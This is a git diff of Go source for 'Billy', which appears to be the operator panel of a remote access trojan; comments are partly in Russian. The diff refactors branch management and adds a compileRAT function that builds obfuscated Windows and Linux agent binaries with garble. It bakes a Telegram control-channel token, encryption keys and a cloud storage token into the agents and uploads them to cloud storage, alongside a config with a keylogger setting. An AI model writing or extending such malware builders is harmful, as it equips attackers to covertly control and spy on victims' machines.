@@ -4,103 +4,43 @@ import (
 	"Billy/internal/branch"
 	"Billy/internal/cli"
 	"Billy/internal/config"
-	"Billy/internal/constants"
 	"Billy/internal/encryption"
+	"Billy/internal/errs"
+	"Billy/internal/storage"
 	"crypto/rand"
 	"encoding/json"
 	"fmt"
 	"os"
+	"os/exec"
 	"path/filepath"
-	"strconv"
-	"strings"
 	"time"
 )
 
-func (a *App) getBranches() int {
-	cli.InfoPrefix("Getting branches...")
-
-	if err := a.storage.CheckTokenValid(); err != nil {
-		cli.ErrorPrefix("Cloud storage not configured: " + err.Error())
-		cli.ColorPrintf("Use '%s' to configure\n", cli.InfoColor, constants.MenuSetCloudStorage)
-		return 0
+func GetBranches(storage storage.CloudStorage, branchManager *branch.Manager) ([]*branch.Branch, error) {
+	if err := storage.CheckTokenValid(); err != nil {
+		return nil, err
 	}
 
-	if err := a.initStorageStructure(); err != nil {
-		cli.ErrorPrefix("Failed to init storage: " + err.Error())
-		return 0
+	if err := initStorageStructure(storage); err != nil {
+		return nil, err
 	}
 
-	branches, err := a.branchManager.GetBranches()
+	branches, err := branchManager.GetBranches()
 	if err != nil {
-		cli.ErrorPrefix("Failed to get branches: " + err.Error())
-		return 0
+		return nil, err
 	}
 
-	if len(branches) == 0 {
-		cli.Info("No branches found")
-		return 0
-	}
-
-	cli.Info("Branches: ")
-	for _, b := range branches {
-		cli.ColorPrintf("  - %s", cli.CyanColor, b.Name)
-		cli.ColorPrintf(" (path: %s, created: %s)\n", cli.WhiteColor, b.Path, b.Created.Format(time.RFC3339))
-		if b.Comment != "" {
-			cli.ColorPrintf("    Comment: %s\n", cli.WhiteColor, b.Comment)
-		}
-	}
-
-	return 0
+	return branches, nil
 }
 
-func (a *App) addBranch() int {
-	if err := a.storage.CheckTokenValid(); err != nil {
-		cli.ErrorPrefix("Cloud storage not configured: " + err.Error())
-		cli.ColorPrintf("Use '%s' to configure\n", cli.InfoColor, constants.MenuSetCloudStorage)
-		return 0
+func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, branchManager *branch.Manager, branchName, controlChannelToken, telegramID string) error {
+	if err := storage.CheckTokenValid(); err != nil {
+		return err
 	}
 
-	if err := a.initStorageStructure(); err != nil {
-		cli.ErrorPrefix("Failed to init storage: " + err.Error())
-		return 0
+	if err := initStorageStructure(storage); err != nil {
+		return err
 	}
-
-	checkbranchName := func(branchName string) (bool, error) {
-		exists, err := a.branchManager.BranchExists(branchName)
-		if err != nil {
-			return false, err
-		}
-		return strings.TrimSpace(branchName) != "" && !exists, nil
-	}
-	branchName, err := cli.GetInputWithCheck("Enter branch name: ", "Branch already exists or lenght = 0. Try again: ", checkbranchName)
-	if err != nil {
-		cli.ErrorPrefix("Failed to get branch name: " + err.Error())
-		return 0
-	}
-
-	checkbotToken := func(token string) (bool, error) {
-		return true, nil // Проверка токена бота
-	}
-	botToken, err := cli.GetInputWithCheck("Enter Telegram bot token: ", "Invalid token. Try again: ", checkbotToken)
-	if err != nil {
-		cli.ErrorPrefix("Failed to get Telegram bot token: " + err.Error())
-		return 0
-	}
-
-	checktelegramID := func(telegramID string) (bool, error) {
-		id, err := strconv.Atoi(telegramID)
-		if err != nil {
-			return false, nil
-		}
-		return id > 0, nil
-	}
-	telegramID, err := cli.GetInputWithCheck("Enter your Telegram ID: ", "Invalid token. Try again: ", checktelegramID)
-	if err != nil {
-		cli.ErrorPrefix("Failed to get Telegram ID: " + err.Error())
-		return 0
-	}
-
-	cli.InfoPrefix("Adding branch...")
 
 	randomPath := filepath.Join(config.BranchesDir, generateRandomPath(32))
 
@@ -111,35 +51,36 @@ func (a *App) addBranch() int {
 		Created: time.Now(),
 	}
 
-	if err := a.branchManager.Create(branch); err != nil {
-		cli.ErrorPrefix("Failed to create branch: " + err.Error())
-		return 0
-	}
+	encryptionKeys := encryption.NewEncryptionKeys()
 
-	err = a.createBranchStructure(branch.Path, botToken, telegramID)
-	if err != nil {
-		cli.ErrorPrefix("Failed to create branch structure: " + err.Error())
-		return 0
-	}
-
-	cli.SuccessPrefix("Branch successfully created.")
-
-	return 0
-}
-
-func (a *App) createBranchStructure(branchPath, botToken, telegramID string) error {
 	tmpDir, err := os.MkdirTemp("", "billy_branch_*")
 	if err != nil {
 		return err
 	}
 	defer os.RemoveAll(tmpDir)
 
-	os.MkdirAll(filepath.Join(tmpDir, "bin"), 0755)
-	os.MkdirAll(filepath.Join(tmpDir, "logs"), 0755)
+	if err := branchManager.Create(branch); err != nil {
+		return err
+	}
 
-	encryptionKeys := encryption.NewEncryptionKeys()
+	if err := createLocalBranchStructure(tmpDir, controlChannelToken, telegramID, *encryptionKeys); err != nil {
+		return err
+	}
 
-	branchConfig := map[string]interface{}{ // Я бы вынес
+	if err := compileRAT(storage, tmpDir, controlChannelToken, branch.Path, *encryptionKeys, storageInfo.Name); err != nil {
+		return err
+	}
+
+	remotePath := branch.Path
+	return storage.UploadDir(tmpDir, remotePath)
+
+}
+
+func createLocalBranchStructure(tmpDir string, botToken, telegramID string, encryptionKeys encryption.EncryptionKeys) error {
+	os.MkdirAll(filepath.Join(tmpDir, config.BinDir), 0755)
+	os.MkdirAll(filepath.Join(tmpDir, config.LogsDir), 0755)
+
+	branchConfig := map[string]interface{}{
 		"General": map[string]interface{}{
 			"Keylogger": 0,
 			"bot_token": botToken,
@@ -166,8 +107,7 @@ func (a *App) createBranchStructure(branchPath, botToken, telegramID string) err
 
 	os.WriteFile(filepath.Join(tmpDir, config.LogsDir, config.LogFile), []byte{}, 0644)
 
-	remotePath := branchPath
-	return a.storage.UploadDir(tmpDir, remotePath)
+	return nil
 }
 
 func encryptConfig(config map[string]interface{}, key string, salt string) (string, error) {
@@ -192,88 +132,96 @@ func generateRandomPath(length int) string {
 	return string(b)
 }
 
-func (a *App) getBranchFromList(branchMsg, ivalidbranchMsg string) (*branch.Branch, error) {
-	branches, err := a.branchManager.GetBranches()
+func compileRAT(storage storage.CloudStorage, tmpDir string, controlChannelToken, branchPath string, encryptionKeys encryption.EncryptionKeys, storageName string) error {
+	pkgPath := config.AgentInjectedPath
+	outputPathLinux := filepath.Join(tmpDir, config.BinDir, config.AgentFileNameLinux)
+	outputPathWindows := filepath.Join(tmpDir, config.BinDir, config.AgentFileNameWindows)
 
+	encryptionKeysJson, err := encryptionKeys.GetWithJson()
 	if err != nil {
-		return nil, err
+		return err
 	}
 
-	cli.ColorPrintln("Branches: ", cli.CyanColor)
-	for i, branch := range branches {
-		cli.ColorPrintf("%d) ", cli.CyanColor, i+1)
-		cli.ColorPrintf("%s\n", cli.WhiteColor, branch.Name)
+	ldflags := fmt.Sprintf("-s -w -X '%[1]s.RawControlChannelToken=%[2]s' "+
+		"-X '%[1]s.RawBranchPath=%[3]s' "+
+		"-X '%[1]s.RawEncryptionKeys=%[4]s' "+
+		"-X '%[1]s.RawCloudStorageName=%[5]s'"+
+		"-X '%[1]s.RawCloudStorageToken=%[6]s' ",
+		pkgPath, controlChannelToken, branchPath, string(encryptionKeysJson), storageName, storage.GetToken())
+
+	cmdWindows := exec.Command("garble", "-tiny", "-literals", "build",
+		"-ldflags", ldflags,
+		"-o", outputPathWindows,
+		config.AgentMainFile)
+	cmdLinux := exec.Command("garble", "-tiny", "-literals", "build",
+		"-ldflags", ldflags,
+		"-o", outputPathLinux,
+		config.AgentMainFile)
+
+	cmdWindows.Env = append(os.Environ(),
+		"GOOS=windows",
+		"GOARCH=amd64",
+		"CGO_ENABLED=0",
+	)
+	cmdLinux.Env = append(os.Environ(),
+		"GOOS=linux",
+		"GOARCH=amd64",
+		"CGO_ENABLED=0",
+	)
+
+	cli.InfoPrefix("Compiling Billy for linux...")
+	if _, err := cmdLinux.CombinedOutput(); err != nil {
+		return err
 	}
 
-	check := func(input string) (bool, error) {
-		choice, err := strconv.Atoi(input)
+	cli.InfoPrefix("Compiling Billy for windows...")
+	if _, err := cmdWindows.CombinedOutput(); err != nil {
+		return err
+	}
 
-		if err != nil {
-			return false, nil
+	return nil
+}
+
+func DeleteBranch(storage storage.CloudStorage, branchManager *branch.Manager, branchName string) error {
+	if err := storage.CheckTokenValid(); err != nil {
+		return err
+	}
+
+	if err := initStorageStructure(storage); err != nil {
+		return err
+	}
+
+	branches, err := branchManager.GetBranches()
+	if err != nil {
+		return err
+	}
+
+	var branch *branch.Branch
+	for _, b := range branches {
+		if b.Name == branchName {
+			branch = b
 		}
-		return choice > 0 && choice <= len(branches), err
 	}
 
-	input, err := cli.GetInputWithCheck(branchMsg, ivalidbranchMsg, check)
-
-	if err != nil {
-		return nil, err
+	if branch == nil {
+		return errs.ErrStorageInvalidBranchName
 	}
 
-	choice, _ := strconv.Atoi(input)
+	if err := branchManager.Delete(branch.Name); err != nil {
+		return err
+	}
 
-	branch := branches[choice-1]
+	if err := storage.Delete(branch.Path, true); err != nil {
+		return err
+	}
 
-	return branch, nil
+	return nil
 }
 
-func (a *App) deleteBranch() int {
-	if err := a.storage.CheckTokenValid(); err != nil {
-		cli.ErrorPrefix("Cloud storage not configured: " + err.Error())
-		cli.ColorPrintf("Use '%s' to configure\n", cli.InfoColor, constants.MenuSetCloudStorage)
-		return 0
+func ManageBranch(storage storage.CloudStorage) error {
+	if err := initStorageStructure(storage); err != nil {
+		return err
 	}
 
-	if err := a.initStorageStructure(); err != nil {
-		cli.ErrorPrefix("Failed to create app: " + err.Error())
-		return 0
-	}
-
-	branch, err := a.getBranchFromList("Index of branch you want to delete: ", "Invalid index. Try again: ")
-	if err != nil {
-		cli.ErrorPrefix("Failed to get branch: " + err.Error())
-		return 0
-	}
-
-	cli.InfoPrefix("Deleting branch...")
-
-	if err := a.branchManager.Delete(branch.Name); err != nil {
-		cli.ErrorPrefix("Failed to delete branch: " + err.Error())
-		return 0
-	}
-
-	if err := a.storage.Delete(branch.Path, true); err != nil {
-		cli.ErrorPrefix("Failed to delete branch: " + err.Error())
-		return 0
-	}
-
-	cli.SuccessPrefix(fmt.Sprintf("Branch '%s' successfully deleted.", branch.Name))
-	return 0
-}
-
-func (a *App) manageBranch() int {
-	cli.InfoPrefix("Managing branch...")
-
-	if err := a.initStorageStructure(); err != nil {
-		cli.ErrorPrefix("Failed to create app: " + err.Error())
-		return 0
-	}
-
-	if err := a.storage.CheckTokenValid(); err != nil {
-		cli.ErrorPrefix("Cloud storage not configured: " + err.Error())
-		cli.ColorPrintf("Use '%s' to configure\n", cli.InfoColor, constants.MenuSetCloudStorage)
-		return 0
-	}
-
-	return 0
+	return nil
 }
